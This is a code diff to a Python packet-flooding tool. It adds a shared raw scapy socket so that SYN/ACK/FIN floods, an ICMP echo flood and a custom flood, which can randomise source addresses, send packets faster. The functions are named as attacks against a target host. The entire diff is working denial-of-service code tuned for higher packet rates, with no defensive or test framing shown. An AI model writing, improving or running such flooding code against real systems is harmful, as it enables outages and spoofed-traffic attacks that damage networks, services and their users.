@@ -232,16 +232,33 @@ def _rand_body(length: int = 256) -> str:
     return "".join(random.choices(string.ascii_letters + string.digits, k=length))
 
 
-_SCAPY: dict[str, Any] = {"state": None}
+_SCAPY: dict[str, Any] = {"state": None, "sock": None}
+
+
+def _scapy_sock():
+    """The single raw L3 socket scapy floods through — opened once per
+    process and reused. scapy's ``send()`` opens a fresh raw socket per
+    call, which stalls the event loop under churn floods (SYN/ACK/FIN/…
+    at thousands of packets per second); the shared socket keeps the
+    per-send cost at one ``sendto``."""
+    if _SCAPY["sock"] is None:
+        from scapy.all import conf
+        _SCAPY["sock"] = conf.L3socket()
+    return _SCAPY["sock"]
+
+
+def _scapy_send(pkt) -> None:
+    """Fire-and-forget one packet on the shared raw socket."""
+    _scapy_sock().send(pkt)
 
 
 def _scapy_ok() -> bool:
-    """Probe raw-socket scapy once; cache the answer (root may be missing)."""
+    """Probe raw-socket scapy once; cache the answer (root may be missing).
+    Opening the raw socket IS the root test (EPERM without it) — cheaper
+    than the old probe packet, which also blocked the loop on first use."""
     if _SCAPY["state"] is None:
         try:
-            from scapy.all import IP, TCP, send
-
-            send(IP(dst="127.0.0.1") / TCP(dport=1), verbose=0)
+            _scapy_sock()
             _SCAPY["state"] = True
         except Exception:
             _SCAPY["state"] = False
@@ -689,7 +706,7 @@ def _register_tcp_methods() -> None:
                 t = ctx.target
                 size = int(ctx.options.get("size", 0))
                 if _scapy_ok():
-                    from scapy.all import IP, TCP, Raw, send
+                    from scapy.all import IP, TCP, Raw
 
                     pkt = IP(dst=t.host) / TCP(
                         dport=t.port,
@@ -702,7 +719,7 @@ def _register_tcp_methods() -> None:
                         ))
                     t0 = time.perf_counter()
                     try:
-                        send(pkt, verbose=0)
+                        _scapy_send(pkt)
                         ctx.record(
                             max((time.perf_counter() - t0) * 1000.0, 0.01),
                             ok=True,
@@ -828,12 +845,12 @@ async def icmp_flood(ctx: AttackContext) -> None:
     """Scapy ICMP echo; UDP fallback when raw sockets are unavailable."""
     t = ctx.target
     if _scapy_ok():
-        from scapy.all import IP, ICMP, send
+        from scapy.all import IP, ICMP
 
         pkt = IP(dst=t.host) / ICMP()
         t0 = time.perf_counter()
         try:
-            send(pkt, verbose=0)
+            _scapy_send(pkt)
             ctx.record(
                 max((time.perf_counter() - t0) * 1000.0, 0.01),
                 ok=True,
@@ -939,7 +956,7 @@ async def custom_flood(ctx: AttackContext) -> None:
             ctx.record(0.0, ok=False)
         return
 
-    from scapy.all import DNS, DNSQR, ICMP, IP, Raw, TCP, UDP, send
+    from scapy.all import DNS, DNSQR, ICMP, IP, Raw, TCP, UDP
 
     src = _random_src(src_mode)
     dst = t.host
@@ -971,7 +988,7 @@ async def custom_flood(ctx: AttackContext) -> None:
 
     t0 = time.perf_counter()
     try:
-        send(pkt, verbose=0)
+        _scapy_send(pkt)
         ctx.record(
             max((time.perf_counter() - t0) * 1000.0, 0.01),
             ok=True,
